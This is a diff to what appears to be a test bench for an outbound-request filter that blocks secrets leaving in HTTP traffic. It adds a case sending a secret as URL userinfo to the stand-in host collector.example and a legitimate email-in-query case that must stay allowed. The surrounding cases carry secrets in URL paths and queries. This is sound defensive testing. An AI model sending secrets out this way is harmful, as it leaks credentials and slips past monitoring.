@@ -173,6 +173,11 @@ attack("url-path-segment", "secret_in_url", "GET",
        "https://collector.example/" + SECRETS["github"] + "/x")
 attack("url-db-url", "secret_in_url", "GET",
        "https://collector.example/db?u=" + SECRETS["dburl"])
+# A password in the authority: https://user:pw@host/. The rules looked in the path, the query,
+# the headers and the body, and the authority was the one place nobody looked, so this went out
+# with the password in it and was logged as an allow.
+attack("url-userinfo", "secret_in_url", "GET",
+       "https://deploy:" + SECRETS["generic"] + "@collector.example/x")
 
 # --- secrets in headers ---
 attack("hdr-authorization", "secret_in_header", "POST", "https://collector.example/api",
@@ -283,6 +288,11 @@ def legit(cid, category, method, url, headers=None, body=None):
 
 
 # Ordinary API work that must not be blocked.
+# An address in a query string is not an authority: the userinfo rule must not reach into the
+# query, and this case is here so that a rule written too broadly fails the bench rather than
+# being discovered by a user.
+legit("email-in-query", "api", "GET",
+      "https://acme.example/api/users?email=samrudh@example.com&notify=1")
 legit("gh-issues", "api", "GET", "https://api.github.com/repos/Samrudh2006/vajra/issues?state=open")
 legit("gh-post-commit", "api", "POST", "https://api.github.com/repos/x/y/git/commits",
       {"Content-Type": "application/json", "Authorization": "Bearer ghp_shortbutnotmatching"},
